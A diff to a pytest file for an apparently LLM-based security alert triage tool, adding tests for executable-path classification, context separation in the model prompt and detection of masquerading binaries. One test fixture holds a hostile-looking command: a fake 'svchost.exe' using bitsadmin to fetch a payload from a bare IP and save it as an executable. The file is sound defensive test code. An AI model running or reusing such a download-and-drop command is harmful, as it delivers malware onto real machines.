@@ -4,7 +4,8 @@ from pathlib import Path
 import pytest
 
 import triage.alerts as alerts_mod
-from triage.alerts import Alert, apply_guardrails, injection_in, load_wazuh_json, playbook, triage_alert
+from triage.alerts import (Alert, apply_guardrails, context_facts, injection_in, load_wazuh_json, path_location,
+                           playbook, triage_alert)
 
 ROOT = Path(__file__).resolve().parent.parent
 
@@ -109,7 +110,7 @@ def test_wazuh_loader(tmp_path):
 
 def test_eval_sets_are_well_formed():
     ids = set()
-    for name in ("soc_alerts_lab.jsonl", "soc_alerts_synthetic.jsonl"):
+    for name in ("soc_alerts_lab.jsonl", "soc_alerts_synthetic.jsonl", "soc_alerts_holdout.jsonl"):
         for line in (ROOT / "data" / "eval" / name).read_text(encoding="utf-8").splitlines():
             r = json.loads(line)
             assert r["id"] not in ids
@@ -117,3 +118,37 @@ def test_eval_sets_are_well_formed():
             assert r["expected_verdict"] in r["acceptable"]
             assert r["expected_verdict"] in ("true_positive", "false_positive")
             assert injection_in(Alert(id=r["id"], rule_title=r["rule_title"], evidence=r["evidence"])) == r["injection"]
+
+
+@pytest.mark.parametrize("path,expected", [
+    ("C:\\Program Files\\Vendor\\agent.exe", "Program Files"),
+    ("C:\\Program Files (x86)\\Vendor\\agent.exe", "Program Files"),
+    ("C:\\Windows\\System32\\reg.exe", "the Windows folder"),
+    ("C:\\Windows\\Temp\\x.exe", "any user can write"),
+    ("C:\\ProgramData\\Vendor\\x.exe", "any user can write"),
+    ("C:\\Users\\a\\AppData\\Local\\Temp\\x.exe", "any user can write"),
+    ("D:\\tools\\x.exe", "another folder"),
+])
+def test_path_location(path, expected):
+    assert expected in path_location(path)
+
+
+def test_context_facts_spot_masquerading_and_ip_urls():
+    a = _alert(evidence={"SourceImage": "C:\\Users\\Public\\svchost.exe",
+                         "CommandLine": "bitsadmin /transfer j http://203.0.113.7/a.png C:\\Users\\Public\\a.exe"})
+    facts = " ".join(context_facts(a))
+    assert "masquerading" in facts and "bare IP" in facts and "C:\\Users\\Public\\a.exe" in facts
+
+
+def test_context_is_sent_apart_from_the_alert(monkeypatch):
+    seen = {}
+
+    def fake(system, user, provider, model=None, json_mode=True):
+        seen["user"] = user
+        return json.dumps({"verdict": "true_positive", "severity": "high", "confidence": 0.9})
+
+    monkeypatch.setattr(alerts_mod, "call_llm", fake)
+    triage_alert(_alert(evidence={"SourceImage": "C:\\Program Files\\EDR\\edr.exe"}), provider="ollama")
+    alert_part, context_part = seen["user"].split("</alert>")
+    assert "Program Files (installed software" in context_part and "<context>" in context_part
+    assert "<context>" not in alert_part
